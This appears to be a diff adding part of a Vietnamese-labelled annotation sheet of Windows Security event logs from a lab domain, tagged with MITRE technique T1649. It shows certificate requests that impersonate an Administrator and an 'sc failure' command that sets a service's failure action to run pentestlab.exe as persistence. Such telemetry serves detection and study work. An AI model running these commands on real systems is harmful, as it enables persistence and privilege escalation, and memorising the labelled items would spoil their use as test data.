+    NewProcessName=C:\Windows\System32\sc.exe
+    TokenElevationType=%%1936
+    ProcessId=0x0000000000002924
+    CommandLine=sc failure W32Time command= "\"c:\Windows\system32\pentestlab.exe\""
+    TargetUserSid=S-1-0-0
+    TargetUserName=-
+    TargetDomainName=-
+    TargetLogonId=0x0000000000000000
+    ParentProcessName=C:\Windows\System32\cmd.exe
+    MandatoryLabel=S-1-16-12288
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
+
+## [50/50] evtx-0215
+
+Nhan Tang 1 da cho: T1649 (Steal or Forge Authentication Certificates)
+
+----------------------------------------------------------------------
+So su kien: 4
+Kenh: Security
+Nguon: Microsoft-Windows-Security-Auditing
+Event ID: 4886, 4887
+May: CDCWPKI01.rootblue.lan
+Khoang thoi gian: 2025-12-16 16:09:07.646711+00:00 den 2025-12-16 16:16:04.960495+00:00
+
+[1] 2025-12-16 16:09:07.646711+00:00 EventID=4886 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=CDCWPKI01.rootblue.lan
+    RequestId=32
+    Requester=ROOTBLUE\domadm
+    Attributes=CertificateTemplate:ESC2_User
+    Subject=CN=Domadm
+    CertificateTemplate=ESC2_User
+    AuthenticationService=NTLM
+    AuthenticationLevel=Privacy
+    DCOMorRPC=RPC
+[2] 2025-12-16 16:09:07.676535+00:00 EventID=4887 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=CDCWPKI01.rootblue.lan
+    RequestId=32
+    Requester=ROOTBLUE\domadm
+    Attributes=CertificateTemplate:ESC2_User
+    Disposition=3
+    SubjectKeyIdentifier=40 37 3c b2 29 26 e2 f2 db 6f 24 bc d4 60 5a 4e 5e ca 02 a0
+    Subject=E=domadm@rootblue.lan, CN=domadm, OU=ADMIN_ACCOUNTS, OU=MANAGEMENT, DC=rootblue, DC=lan
+    SubjectAlternativeName=Other Name: Principal Name=domadm@rootblue.lan RFC822 Name=domadm@rootblue.lan
+    CertificateTemplate=ESC2_User
+    SerialNumber=4800000020d06101ad5b3c2779000000000020
+    AuthenticationService=NTLM
+    AuthenticationLevel=Privacy
+    DCOMorRPC=RPC
+[3] 2025-12-16 16:16:04.790813+00:00 EventID=4886 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=CDCWPKI01.rootblue.lan
+    RequestId=33
+    Requester=ROOTBLUE\domadm
+    Attributes=CertificateTemplate:User
+    Subject=CN=Administrator
+    CertificateTemplate=User
+    AuthenticationService=NTLM
+    AuthenticationLevel=Privacy
+    DCOMorRPC=RPC
+[4] 2025-12-16 16:16:04.960495+00:00 EventID=4887 Channel=Security Provider=Microsoft-Windows-Security-Auditing Computer=CDCWPKI01.rootblue.lan
+    RequestId=33
+    Requester=ROOTBLUE\domadm
+    Attributes=CertificateTemplate:User
+    Disposition=3
+    SubjectKeyIdentifier=6c c0 ad a9 62 5d 1d ac 23 0f 3b 3a 9a 88 ee 1a f3 4a 85 34
+    Subject=CN=Administrator, CN=Users, DC=rootblue, DC=lan
+    SubjectAlternativeName=Other Name: Principal Name=administrator@rootblue.lan
+    CertificateTemplate=User
+    SerialNumber=4800000021ad1413a0af53fe18000000000021
+    AuthenticationService=NTLM
+    AuthenticationLevel=Privacy
+    DCOMorRPC=RPC
+----------------------------------------------------------------------
+
+  BO SUNG :
+  CHAC    :
+  GHI CHU :
+  PHUT    :
+
